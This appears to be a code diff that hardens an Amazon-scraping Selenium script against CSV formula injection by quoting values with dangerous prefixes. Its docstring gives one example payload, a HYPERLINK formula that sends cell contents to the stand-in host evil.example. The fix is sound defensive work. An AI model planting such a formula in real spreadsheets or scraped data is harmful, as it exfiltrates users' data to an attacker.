@@ -9,6 +9,27 @@ import csv
 # Constants
 filename = 'saved_search.csv'
 
+_CSV_DANGEROUS_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def csv_safe(value):
+    """
+    Neutralize CSV/spreadsheet formula injection (CWE-1236).
+
+    Product name/price/url fields are scraped directly from Amazon
+    listing text, which is attacker-influenceable by anyone who can list
+    a product (a malicious/compromised seller). They're written verbatim
+    into saved_search.csv via csv.DictWriter; if a value starts with
+    =, +, -, or @, it becomes a live formula when the CSV is later opened
+    in Excel/Sheets -- e.g. a listing titled
+    '=HYPERLINK("http://evil.example/?d="&A1,"x")' would execute rather
+    than display as text. Prefixing with a single quote is the standard
+    mitigation: Excel treats a leading ' as "force text".
+    """
+    if isinstance(value, str) and value.startswith(_CSV_DANGEROUS_PREFIXES):
+        return "'" + value
+    return value
+
 def initialize_selenium():
     driver = webdriver.Chrome()
     driver.implicitly_wait(3)
@@ -69,7 +90,7 @@ def get_product_info(element):
     except:
         print('no product url found')
 
-    return product
+    return {k: csv_safe(v) for k, v in product.items()}
 
 def save_products_to_csv(products):
     try:
